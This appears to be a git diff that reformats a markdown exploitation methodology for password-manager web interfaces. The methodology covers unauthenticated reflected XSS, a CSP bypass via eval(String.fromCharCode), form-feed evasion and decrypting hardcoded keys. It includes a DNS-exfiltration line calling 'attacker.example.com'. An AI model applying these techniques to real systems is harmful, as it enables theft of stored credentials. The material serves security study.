@@ -2,14 +2,21 @@
 
 ## Overview
 
-Password manager web interfaces expose utility endpoints (cron humanizers) reflecting user input w/o sanitization, accessible w/o auth. CSP blocks external script load → `eval(String.fromCharCode(...))` bypasses. Injected code walks app's authenticated API, exfils credentials via DNS subdomains — channel bypassing strict CSP+CORS. Server binary may reveal hardcoded DPAPI entropy + AES keys → offline decryption of entire credential DB.
+Password manager web interfaces expose utility endpoints (cron humanizers)
+reflecting user input w/o sanitization, accessible w/o auth. CSP blocks external
+script load → `eval(String.fromCharCode(...))` bypasses. Injected code walks
+app's authenticated API, exfils credentials via DNS subdomains — channel
+bypassing strict CSP+CORS. Server binary may reveal hardcoded DPAPI entropy +
+AES keys → offline decryption of entire credential DB.
 
 ## Indicators of Vulnerability
 
 - Endpoint accepts string param, reflects in HTML w/o encoding
-- App CSP blocks `script-src` to external origins but doesn't block `unsafe-eval`
+- App CSP blocks `script-src` to external origins but doesn't block
+  `unsafe-eval`
 - App API endpoints same-origin-accessible from injected script context
-- Server binary exposes classes named `Obfuscation`, `CryptoHelper` w/ hardcoded byte arrays
+- Server binary exposes classes named `Obfuscation`, `CryptoHelper` w/ hardcoded
+  byte arrays
 
 ## Exploitation Methodology
 
@@ -20,7 +27,8 @@ Password manager web interfaces expose utility endpoints (cron humanizers) refle
    # Confirm "test" appears in HTML response body
    ```
 
-2. **ID payload constraints** — spaces = field separators; quotes break cron; use `%0C` (form feed) or `String.fromCharCode`.
+2. **ID payload constraints** — spaces = field separators; quotes break cron;
+   use `%0C` (form feed) or `String.fromCharCode`.
 
 3. **Craft XSS trigger** — SVG `onload` w/ newline-encoded whitespace bypass:
 
@@ -118,8 +126,15 @@ byte[] additionalEntropy = { 0x9D, 0x38, 0x4A, 0xB6, 0x2D, 0x0E, 0x4E, 0x2F,
 
 ## Key Takeaways
 
-- `eval(String.fromCharCode(...))` bypasses CSP blocking external script load when `unsafe-eval` not explicitly blocked — always check.
-- DNS exfil bypasses strict CSP+CORS entirely: `fetch('https://<data>.attacker.example.com')` triggers DNS lookup to attacker NS.
-- Unauthenticated expression-parsing endpoints (cron, regex, template) = high-value XSS targets.
-- Hardcoded symmetric keys (AES, DPAPI entropy) in compiled assemblies = catastrophic: single decompile decrypts every stored credential.
-- Format constraints preventing spaces/quotes: SVG `onload` w/ form-feed (`%0C`), backtick template literals, `String.fromCharCode` = standard evasion primitives.
+- `eval(String.fromCharCode(...))` bypasses CSP blocking external script load
+  when `unsafe-eval` not explicitly blocked — always check.
+- DNS exfil bypasses strict CSP+CORS entirely:
+  `fetch('https://<data>.attacker.example.com')` triggers DNS lookup to attacker
+  NS.
+- Unauthenticated expression-parsing endpoints (cron, regex, template) =
+  high-value XSS targets.
+- Hardcoded symmetric keys (AES, DPAPI entropy) in compiled assemblies =
+  catastrophic: single decompile decrypts every stored credential.
+- Format constraints preventing spaces/quotes: SVG `onload` w/ form-feed
+  (`%0C`), backtick template literals, `String.fromCharCode` = standard evasion
+  primitives.
